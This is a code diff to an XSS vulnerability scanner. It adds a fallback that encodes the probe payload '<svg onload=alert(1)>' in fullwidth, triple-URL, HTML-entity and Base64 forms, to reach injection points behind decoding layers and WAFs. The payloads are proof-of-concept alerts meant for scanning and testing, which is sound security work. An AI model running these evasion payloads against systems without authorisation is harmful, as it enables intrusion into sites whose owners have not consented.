@@ -13,9 +13,11 @@ tools):
 """
 from __future__ import annotations
 
+import base64
 import re
 import secrets
 import threading
+import urllib.parse
 from concurrent.futures import ThreadPoolExecutor
 
 from . import payloads, transform
@@ -97,6 +99,33 @@ _QUOTE_FREE_JS_FALLBACKS = {
         "x;alert(1);//",
     ),
 }
+
+# Phase 263: markup reflection contexts where a non-WAF target may decode
+# nested transport/encoding layers (triple URL, one-pass HTML entities,
+# Base64-then-URL) before reflecting.  The main loop already covers fullwidth
+# NFKC via its ``fullwidth`` transform; this bounded fallback covers the
+# decode stacks the static transform list does not contain.
+_ENCODED_REFLECTION_CONTEXTS = frozenset({
+    "html_element", "svg_context", "math_context",
+})
+
+
+def _fullwidth_markup(s: str) -> str:
+    """Map ASCII punctuation to fullwidth forms, keeping alphanumerics/``_``.
+
+    Phase 263: an NFKC-normalising target turns the fullwidth punctuation back
+    into ``<svg onload=...>`` while the probe token stays byte-identical
+    (``t_fullwidth`` converts the token itself, which makes the scanner's
+    token-presence guard skip the variant before it is ever sent).
+    """
+    out = []
+    for ch in s:
+        o = ord(ch)
+        if 0x21 <= o <= 0x7E and not (ch.isalnum() or ch == "_"):
+            out.append(chr(o - 0x21 + 0xFF01))
+        else:
+            out.append(ch)
+    return "".join(out)
 
 _log = get_logger("scanner")
 
@@ -777,12 +806,47 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                                else params.get(param)) or ""
                 enc0 = (pre_mod.detect_structure(orig_value0)
                         if orig_value0 else "none")
-                if enc0 != "none" and self._try_pre_encoded(
+                _encoded_ok = False
+                if enc0 != "none":
+                    _encoded_ok = self._try_pre_encoded(
                         req, url, method, params, data, param, is_body,
-                        orig_value0, enc0, "html_element"):
-                    self.coverage.record_param(url, param, in_body=is_body,
-                                               method=method, confirmed=True)
-                    self.coverage.record_finding(url, method)
+                        orig_value0, enc0, "html_element")
+                    if _encoded_ok:
+                        self.coverage.record_param(url, param, in_body=is_body,
+                                                   method=method, confirmed=True)
+                        self.coverage.record_finding(url, method)
+                if not _encoded_ok:
+                    # Phase 263: an endpoint can unconditionally decode a
+                    # container while the ORIGINAL value ("a") is too short to
+                    # look like one (XSSMaze realworld-encoding-level4 returns
+                    # "Decode Error" for the plain marker).  Probe with
+                    # base64(marker); if the decoded marker reflects, run the
+                    # encoded-reflection fallback on the observed context.
+                    _bm = base64.b64encode(
+                        marker.encode("utf-8")).decode("ascii")
+                    _bp = self._set_param(params, data, param, _bm, is_body)
+                    _sp, _sd = self._skip_filtered(_bp["params"], _bp["data"])
+                    try:
+                        _bresp = req.request(method, url, params=_sp,
+                                             data=_sd)
+                        self._bump()
+                        self.coverage.record_request(url, method)
+                    except Exception:
+                        _bresp = None
+                    if _bresp is not None and marker in (_bresp.text or ""):
+                        _bsel = ctx.analyze_all(_bresp.text, marker)
+                        _bctx = _bsel["context"]
+                        if _bctx in _ENCODED_REFLECTION_CONTEXTS:
+                            self.coverage.record_param(
+                                url, param, in_body=is_body, method=method,
+                                reflected=True, context=_bctx)
+                            if self._try_encoded_reflection(
+                                    req, url, method, params, data, param,
+                                    is_body, _bctx):
+                                self.coverage.record_param(
+                                    url, param, in_body=is_body,
+                                    method=method, confirmed=True)
+                                self.coverage.record_finding(url, method)
                 return  # not reflected -> skip
         else:
             reflected_marker = marker
@@ -973,6 +1037,13 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
         # with the quote-free regex stamp before moving to the fallback layers.
         if not confirmed and not marker_escaped and not csp_strict:
             confirmed = self._try_quote_free_js(
+                req, url, method, params, data, param, is_body, context)
+        # Phase 263: nested URL / HTML-entity / Base64+URL decode stacks in
+        # markup contexts do not advertise a WAF, so the WAF-gated
+        # multi-encode chains never ran; try the three bounded shapes here.
+        if (not confirmed and not marker_escaped and not csp_strict
+                and context in _ENCODED_REFLECTION_CONTEXTS):
+            confirmed = self._try_encoded_reflection(
                 req, url, method, params, data, param, is_body, context)
         # Phase 33: parameter position shifting (Burp-style).  WAFs often
         # guard only the parameter's ORIGINAL location (query or body).
@@ -1443,6 +1514,83 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 self.coverage.record_finding(url, method)
                 break
 
+
+    def _try_encoded_reflection(self, req, url, method, params, data,
+                                param, is_body, context):
+        """Phase 263: bounded fallback for markup endpoints that decode
+        nested encodings before reflecting.
+
+        Tries decode stacks that do not advertise a WAF and are not covered
+        by ``_DEFAULT_TRANSFORMS``: fullwidth punctuation (token-preserving
+        NFKC), triple URL encoding (plus the client's own encoding = four
+        decodes on the wire), selective HTML-entity encoding of the
+        decoder-relevant characters, Base64-of-URL-encoded payload and plain
+        Base64.  Confirmation still uses ``verify_semantic`` +
+        ``payload_survived``.
+        """
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' encoded-reflection fallback")
+        for chain_name in ("fullwidth_markup", "triple_url_encode",
+                           "html_entity_selective", "b64_url_encode",
+                           "b64_encode"):
+            self._check_cancel()
+            token = "xssv_" + secrets.token_hex(4)
+            marked = verifier.mark("<svg onload=alert(1)>", token)
+            if token not in marked:
+                continue
+            if chain_name == "fullwidth_markup":
+                variant = _fullwidth_markup(marked)
+            elif chain_name == "triple_url_encode":
+                variant = urllib.parse.quote(
+                    urllib.parse.quote(
+                        urllib.parse.quote(marked, safe=""), safe=""),
+                    safe="")
+            elif chain_name == "html_entity_selective":
+                variant = (marked.replace("&", "&amp;")
+                           .replace("<", "&lt;").replace(">", "&gt;")
+                           .replace('"', "&quot;").replace("'", "&#39;"))
+            elif chain_name == "b64_url_encode":
+                one = urllib.parse.quote(marked, safe="")
+                variant = base64.b64encode(one.encode("utf-8")).decode("ascii")
+            else:
+                variant = base64.b64encode(
+                    marked.encode("utf-8")).decode("ascii")
+            # No literal-token guard here: base64 hides the token until the
+            # app decodes it, and fullwidth/URL/entity variants keep the token
+            # recoverable; `verify_semantic` still requires it in the response.
+            self.coverage.record_param(url, param, in_body=is_body,
+                                       method=method,
+                                       payload_class=context,
+                                       payloads_sent=1)
+            probe = self._set_param(params, data, param, variant, is_body)
+            try:
+                resp = req.request(method, url, params=probe["params"],
+                                   data=probe["data"])
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            w = wafmod.detect(resp)
+            if w["waf"]:
+                with self._lock:
+                    if not self.waf_name:
+                        self.waf_name = w["waf"]
+            if w["blocked"] and w["reason"]:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v["confirmed"]:
+                continue
+            if not verifier.payload_survived(resp_text, variant):
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         context, variant, [chain_name], v, resp, token)
+            return True
+        return False
 
     def _try_quote_free_js(self, req, url, method, params, data, param,
                            is_body, context):
